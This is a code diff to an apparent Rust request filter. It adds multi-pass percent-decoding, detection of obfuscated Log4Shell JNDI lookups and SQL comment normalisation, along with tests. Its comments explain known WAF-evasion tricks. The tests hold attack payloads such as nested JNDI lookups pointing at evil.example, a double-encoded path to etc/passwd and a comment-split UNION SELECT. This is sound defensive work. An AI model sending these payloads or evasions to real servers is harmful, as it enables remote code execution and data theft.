@@ -48,12 +48,7 @@ fn hex_digit(b: u8) -> Option<u8> {
     }
 }
 
-/// A conservative percent-decoder: `%XX` becomes its byte, a form's `+` becomes a space when
-/// asked for, and anything else, including a lone `%` not followed by two hex digits, is left
-/// alone. Good enough to see through the plain encoding real scanning tools use; not a full,
-/// spec-correct URI decoder, and it is only ever used to look for a pattern, never to decide
-/// what the path or query actually names.
-fn decode(s: &str, plus_is_space: bool) -> String {
+fn decode_once(s: &str, plus_is_space: bool) -> String {
     let bytes = s.as_bytes();
     let mut out = Vec::with_capacity(bytes.len());
     let mut i = 0;
@@ -72,12 +67,45 @@ fn decode(s: &str, plus_is_space: bool) -> String {
     String::from_utf8_lossy(&out).into_owned()
 }
 
+/// A conservative percent-decoder, applied up to three times. `%XX` becomes its byte, a form's
+/// `+` becomes a space when asked for, and anything else, including a lone `%` not followed by
+/// two hex digits, is left alone. Decoding more than once exists for one real reason: `%252e` is
+/// `%2e` once decoded and `.` only after a second pass, and double encoding exactly like this is
+/// a [documented WAF bypass](https://owasp.org/www-community/Double_Encoding) — the same class
+/// behind a 2025 bypass of the Coraza WAF (CVE-2025-29914). Stopping at three passes, rather
+/// than decoding until nothing changes, bounds the work a single request can demand.
+/// Not a full, spec-correct URI decoder, and only ever used to look for a pattern, never to
+/// decide what the path or query actually names.
+fn decode(s: &str, plus_is_space: bool) -> String {
+    let mut out = decode_once(s, plus_is_space);
+    for _ in 0..2 {
+        let next = decode_once(&out, plus_is_space);
+        if next == out {
+            break;
+        }
+        out = next;
+    }
+    out
+}
+
 fn has_traversal(decoded: &str) -> bool {
     decoded.contains("../") || decoded.contains("..\\")
 }
 
+/// `${jndi:` once decoded, or a second shape real attacks moved to once that simple one started
+/// getting caught: nested `${...}` substitutions breaking up the trigger word, which the exploit
+/// can afford to do because the thing that actually has to stay intact is the network address it
+/// connects to. [Cloudflare's own account of how Log4Shell scanning evolved](https://blog.cloudflare.com/exploitation-of-cve-2021-44228-before-public-disclosure-and-evolution-of-waf-evasion-patterns)
+/// describes exactly this shift. Two or more `${` in one value, sitting next to one of the
+/// lookup protocols the payload needs to work at all, is a pattern ordinary text does not
+/// produce by chance.
 fn has_jndi(s: &str) -> bool {
-    contains_ci(s, "${jndi:")
+    if contains_ci(s, "${jndi:") {
+        return true;
+    }
+    let nested = s.matches("${").count() >= 2;
+    let protocol = ["ldap:", "ldaps:", "rmi:", "dns:", "iiop:", "corba:", "nis:", "nds:"].iter().any(|p| contains_ci(s, p));
+    nested && protocol
 }
 
 /// `sleep(`, `pg_sleep(` or `benchmark(` followed by a number and a closing paren: the shape of
@@ -104,8 +132,44 @@ fn has_sleep_probe(s: &str) -> bool {
 const SQL_SIGNATURES: &[&str] =
     &["union select", "union all select", "' or '1'='1", "\" or \"1\"=\"1", "or 1=1--", "or 1=1#", "; drop table", "; drop database"];
 
+/// Replaces every `/*...*/` comment with a space and collapses any run of whitespace to one
+/// space. [The most effective documented bypass of signature-based SQL injection filters is
+/// inline comments used as a separator](https://owasp.org/index.php/SQL_Injection_Bypassing_WAF)
+/// between keywords, e.g. `UNION/**/SELECT`; this undoes exactly that. It does not undo a
+/// comment used to split a single keyword in half (`SEL/*x*/ECT`), which the ModSecurity CRS
+/// team itself has called next to impossible to generalise against with a fixed pattern; that
+/// case is not caught here either.
+fn normalize_sql(s: &str) -> String {
+    let mut stripped = String::with_capacity(s.len());
+    let mut rest = s;
+    while let Some(start) = rest.find("/*") {
+        stripped.push_str(&rest[..start]);
+        stripped.push(' ');
+        rest = match rest[start + 2..].find("*/") {
+            Some(end) => &rest[start + 2 + end + 2..],
+            None => "",
+        };
+    }
+    stripped.push_str(rest);
+    let mut out = String::with_capacity(stripped.len());
+    let mut last_was_space = false;
+    for c in stripped.chars() {
+        if c.is_whitespace() {
+            if !last_was_space {
+                out.push(' ');
+            }
+            last_was_space = true;
+        } else {
+            out.push(c);
+            last_was_space = false;
+        }
+    }
+    out
+}
+
 fn has_sql_probe(s: &str) -> bool {
-    SQL_SIGNATURES.iter().any(|sig| contains_ci(s, sig)) || has_sleep_probe(s)
+    let normalized = normalize_sql(s);
+    SQL_SIGNATURES.iter().any(|sig| contains_ci(&normalized, sig)) || has_sleep_probe(&normalized)
 }
 
 /// Only the headers an attacker can set, and that a scanner realistically abuses to deliver a
@@ -164,11 +228,31 @@ mod tests {
     }
 
     #[test]
+    fn double_encoded_traversal_is_still_caught() {
+        // %25 is a percent sign, so %252e%252e%252f is %2e%2e%2f once, and "../" only once more.
+        assert_eq!(check("/files", Some("f=%252e%252e%252f%252e%252e%252fetc%252fpasswd"), &HeaderMap::new()), Some(Rule::PathTraversal));
+        assert_eq!(check("/files", Some("f=%2525%2525"), &HeaderMap::new()), None, "repeated encoding of the percent sign itself is not a traversal");
+    }
+
+    #[test]
     fn jndi_is_checked_in_headers_too() {
         assert_eq!(check("/", None, &headers(&[("user-agent", "${jndi:ldap://evil.example/a}")])), Some(Rule::Jndi));
         assert_eq!(check("/${jndi:rmi://x}", None, &HeaderMap::new()), Some(Rule::Jndi));
         assert_eq!(check("/", None, &headers(&[("accept", "application/${jndi:x}")])), None, "not a header a scanner would use, so not checked");
         assert_eq!(check("/", None, &headers(&[("user-agent", "Mozilla/5.0 interested in JNDI lookups")])), None, "the word, not the syntax");
+    }
+
+    #[test]
+    fn obfuscated_jndi_is_caught_by_its_nesting_and_protocol_not_the_word() {
+        // The real evasion: "jndi" itself is split across a substitution, so it is never a
+        // contiguous substring, but the exploit still needs a real protocol to connect with.
+        assert_eq!(check("/", None, &headers(&[("user-agent", "${${::-j}ndi:ldap://evil.example/a}")])), Some(Rule::Jndi));
+        assert_eq!(check("/", None, &headers(&[("user-agent", "${${lower:j}${lower:n}di:rmi://evil.example/a}")])), Some(Rule::Jndi));
+        assert_eq!(
+            check("/", None, &headers(&[("user-agent", "${env:PATH}")])),
+            None,
+            "one substitution with no lookup protocol is not the shape of an exploit"
+        );
     }
 
     #[test]
@@ -181,6 +265,14 @@ mod tests {
         assert_eq!(check("/x", Some("q=please+select+an+option"), &HeaderMap::new()), None);
         assert_eq!(check("/x", Some("note=I+slept+well"), &HeaderMap::new()), None, "sleep as a word, not a call");
         assert_eq!(check("/x", Some("code=asleep(x)"), &HeaderMap::new()), None, "no digit before the close paren, so not the shape of a probe");
+    }
+
+    #[test]
+    fn a_comment_used_to_split_keywords_does_not_hide_the_phrase() {
+        // The most common documented bypass of signature-based SQL filters: inline comments
+        // standing in for the space between keywords.
+        assert_eq!(check("/x", Some("id=1/**/UNION/**/SELECT/**/user,pass/**/FROM/**/users"), &HeaderMap::new()), Some(Rule::SqlProbe));
+        assert_eq!(check("/x", Some("note=a/**/comment/**/is/**/not/**/a/**/probe"), &HeaderMap::new()), None);
     }
 
     #[test]
